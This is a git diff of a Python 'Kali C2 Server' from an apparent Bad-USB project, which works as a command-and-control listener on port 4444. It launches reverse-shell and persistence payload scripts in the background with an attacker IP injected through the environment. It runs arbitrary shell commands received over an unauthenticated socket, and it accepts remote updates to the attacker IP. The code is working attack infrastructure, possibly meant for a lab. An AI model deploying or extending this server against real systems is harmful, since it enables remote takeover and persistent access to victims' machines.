@@ -1,3 +1,10 @@
+#!/usr/bin/env python3
+"""
+Kali C2 Server - listens on port 4444
+- Auto-detects local IP
+- Receives ATTACKER_IP from Windows Dashboard
+- Runs payloads and returns JSON results
+"""
 import socket
 import subprocess
 import threading
@@ -5,6 +12,9 @@ import os
 import json
 import time
 
+# ============================================
+# Configuration
+# ============================================
 HOST = "0.0.0.0"
 PORT = 4444
 REPO_DIR = "/tmp/Bad-USB"
@@ -12,17 +22,50 @@ PAYLOAD_DIR = os.path.join(REPO_DIR, "payloads")
 CONFIG_FILE = os.path.join(REPO_DIR, "config.json")
 END_MARKER = b"<<<END_OF_OUTPUT>>>"
 
-# Load config (kali password, etc.)
+# ============================================
+# Auto-detect Kali IP
+# ============================================
+def get_local_ip():
+    """Detect the local IP address dynamically"""
+    s = socket.socket(socket.AF_INET, socket.SOCK_DGRAM)
+    try:
+        s.connect(('10.255.255.255', 1))
+        IP = s.getsockname()[0]
+    except Exception:
+        IP = '127.0.0.1'
+    finally:
+        s.close()
+    return IP
+
+# ============================================
+# Load/Save config
+# ============================================
 def load_config():
-    default = {"kali_pass": "kali", "target_ip": "192.168.153.129"}
+    default = {
+        "kali_pass": "kali",
+        "target_ip": get_local_ip(),
+        "attacker_ip": "192.168.1.10"
+    }
     try:
         with open(CONFIG_FILE) as f:
             return {**default, **json.load(f)}
     except:
+        with open(CONFIG_FILE, 'w') as f:
+            json.dump(default, f, indent=4)
         return default
+
+def save_config():
+    try:
+        with open(CONFIG_FILE, 'w') as f:
+            json.dump(CONFIG, f, indent=4)
+    except Exception as e:
+        print(f"[!] Failed to save config: {e}")
 
 CONFIG = load_config()
 
+# ============================================
+# Helper functions
+# ============================================
 def send_json(conn, obj):
     """Send structured JSON response"""
     payload = json.dumps(obj).encode()
@@ -40,14 +83,18 @@ def run_script(script):
     if not os.path.exists(path):
         return {"script": script, "status": "error", "error": "Script not found"}
 
-    # Reverse shell scripts run in background
+    env = os.environ.copy()
+    env["KALI_PASS"] = CONFIG["kali_pass"]
+    env["ATTACKER_IP"] = CONFIG.get("attacker_ip", "192.168.1.10")
+    env["TARGET_IP"] = CONFIG.get("target_ip", "127.0.0.1")
+
+    # Reverse shell and persistence scripts run in background
     if "shell" in script or "persist" in script:
-        env = os.environ.copy()
-        env["KALI_PASS"] = CONFIG["kali_pass"]
-        env["ATTACKER_IP"] = CONFIG.get("attacker_ip", "192.168.153.1")
-        subprocess.Popen(["bash", path], env=env,
-                         stdout=subprocess.DEVNULL,
-                         stderr=subprocess.DEVNULL)
+        subprocess.Popen(
+            ["bash", path], env=env,
+            stdout=subprocess.DEVNULL,
+            stderr=subprocess.DEVNULL
+        )
         return {
             "script": script,
             "status": "launched",
@@ -55,31 +102,22 @@ def run_script(script):
         }
 
     # Other scripts: wait for completion, parse JSON output
-    env = os.environ.copy()
-    env["KALI_PASS"] = CONFIG["kali_pass"]
-    env["ATTACKER_IP"] = CONFIG.get("attacker_ip", "192.168.153.1")
-
     try:
         proc = subprocess.run(
-            ["bash", path],
-            env=env,
-            capture_output=True,
-            text=True,
-            timeout=300  # 5 min max
+            ["bash", path], env=env,
+            capture_output=True, text=True, timeout=300
         )
         stdout = proc.stdout.strip()
-
+        
         # Try to parse JSON from stdout
         try:
-            # Find JSON object in output
             start = stdout.find("{")
             end = stdout.rfind("}") + 1
             if start >= 0 and end > start:
-                result = json.loads(stdout[start:end])
-                return result
+                return json.loads(stdout[start:end])
         except json.JSONDecodeError:
             pass
-
+        
         # Fallback: return raw text
         return {
             "script": script,
@@ -94,13 +132,21 @@ def run_script(script):
     except Exception as e:
         return {"script": script, "status": "error", "error": str(e)}
 
+# ============================================
+# Client handler
+# ============================================
 def handle_client(conn, addr):
     print(f"[+] Windows connected: {addr[0]}:{addr[1]}")
     try:
-        send_json(conn, {"type": "init", "scripts": list_payloads(), "config": {
-            "kali_ip": "192.168.153.129", "attacker_ip": CONFIG.get("attacker_ip")
-        }})
-
+        send_json(conn, {
+            "type": "init",
+            "scripts": list_payloads(),
+            "config": {
+                "kali_ip": CONFIG["target_ip"],
+                "attacker_ip": CONFIG.get("attacker_ip")
+            }
+        })
+        
         while True:
             data = conn.recv(8192)
             if not data:
@@ -109,24 +155,37 @@ def handle_client(conn, addr):
             if not line:
                 continue
             print(f"[>] {line}")
-
-            if line == "EXIT":
+            
+            # 🔥 استقبال IP الـ Windows
+            if line.startswith("SET_ATTACKER_IP "):
+                attacker_ip = line[16:].strip()
+                CONFIG["attacker_ip"] = attacker_ip
+                save_config()
+                print(f"[+] Attacker IP set to: {attacker_ip}")
+                send_json(conn, {
+                    "type": "info",
+                    "message": f"Attacker IP updated to {attacker_ip}"
+                })
+            
+            elif line == "EXIT":
                 send_json(conn, {"type": "bye"})
                 break
-
+            
             elif line == "REFRESH":
                 send_json(conn, {"type": "scripts", "scripts": list_payloads()})
-
+            
             elif line.startswith("RUN "):
                 script = line[4:].strip()
                 result = run_script(script)
                 send_json(conn, {"type": "result", "data": result})
-
+            
             elif line.startswith("CMD "):
                 cmd = line[4:].strip()
                 try:
-                    r = subprocess.run(cmd, shell=True, capture_output=True,
-                                       text=True, timeout=60)
+                    r = subprocess.run(
+                        cmd, shell=True, capture_output=True,
+                        text=True, timeout=60
+                    )
                     out = r.stdout + r.stderr
                     send_json(conn, {
                         "type": "result",
@@ -138,24 +197,34 @@ def handle_client(conn, addr):
                     })
                 except Exception as e:
                     send_json(conn, {"type": "error", "error": str(e)})
+            
             else:
                 send_json(conn, {"type": "error", "error": "Unknown command"})
+    
     except Exception as e:
         print(f"[-] Error: {e}")
     finally:
         conn.close()
         print(f"[-] Disconnected: {addr}")
 
+# ============================================
+# Main server
+# ============================================
 def main():
     s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
     s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
     s.bind((HOST, PORT))
-    s.listen(1)
+    s.listen(5)
     print(f"[*] Kali Server listening on {HOST}:{PORT}")
+    print(f"[*] Auto-detected Kali IP: {CONFIG['target_ip']}")
     print(f"[*] Config: {CONFIG}")
+    print(f"[*] Waiting for Windows Dashboard to connect...")
+    
     while True:
         conn, addr = s.accept()
-        threading.Thread(target=handle_client, args=(conn, addr), daemon=True).start()
+        threading.Thread(
+            target=handle_client, args=(conn, addr), daemon=True
+        ).start()
 
 if __name__ == "__main__":
     main()
